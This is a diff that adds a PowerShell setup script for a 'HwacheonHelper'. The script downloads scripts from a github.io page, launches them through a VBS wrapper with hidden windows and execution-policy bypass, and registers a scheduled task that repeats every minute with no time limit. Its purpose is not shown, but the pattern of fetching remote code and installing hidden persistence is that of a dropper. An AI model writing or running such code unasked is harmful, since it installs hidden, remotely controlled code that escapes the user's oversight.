@@ -1,0 +1,15 @@
+$ProgressPreference='SilentlyContinue'; Clear-Host
+$d="$env:LOCALAPPDATA\hwacheon\helper"; New-Item -ItemType Directory -Force $d | Out-Null; $ErrorActionPreference='Continue'
+$u='https://psk5147-bot.github.io/parts-inventory/deals/home/'
+Get-CimInstance Win32_Process -Filter "name='powershell.exe'" | ? { $_.CommandLine -like '*hwacheon\helper*' } | % { Stop-Process -Id $_.ProcessId -Force }
+Invoke-WebRequest -UseBasicParsing "${u}helper.ps1.txt?$(Get-Random)" -OutFile "$d\helper.ps1"
+Invoke-WebRequest -UseBasicParsing "${u}pause.js.txt?$(Get-Random)" -OutFile "$d\pause.js"
+Set-Content "$d\run.vbs" 'Set s=CreateObject("WScript.Shell"): d=Left(WScript.ScriptFullName,InStrRev(WScript.ScriptFullName,"\")): s.Run "powershell.exe -NoProfile -STA -ExecutionPolicy Bypass -WindowStyle Hidden -File """ & d & "helper.ps1""",0,True' -Encoding ASCII
+$a=New-ScheduledTaskAction -Execute 'wscript.exe' -Argument "`"$d\run.vbs`""
+$t=New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(-1) -RepetitionInterval (New-TimeSpan -Minutes 1)
+$s=New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -MultipleInstances IgnoreNew -ExecutionTimeLimit ([TimeSpan]::Zero)
+Register-ScheduledTask -TaskName 'HwacheonHelper' -Action $a -Trigger $t -Settings $s -Force | Select-Object TaskName,State | Out-String
+Start-ScheduledTask HwacheonHelper; Start-Sleep 9
+Get-CimInstance Win32_Process -Filter "name='powershell.exe'" | ? { $_.CommandLine -like '*hwacheon\helper*' } | % { "on $($_.ProcessId)" }
+Get-Content "$d\log.txt" -Encoding UTF8 -Tail 14
+"END-H1"
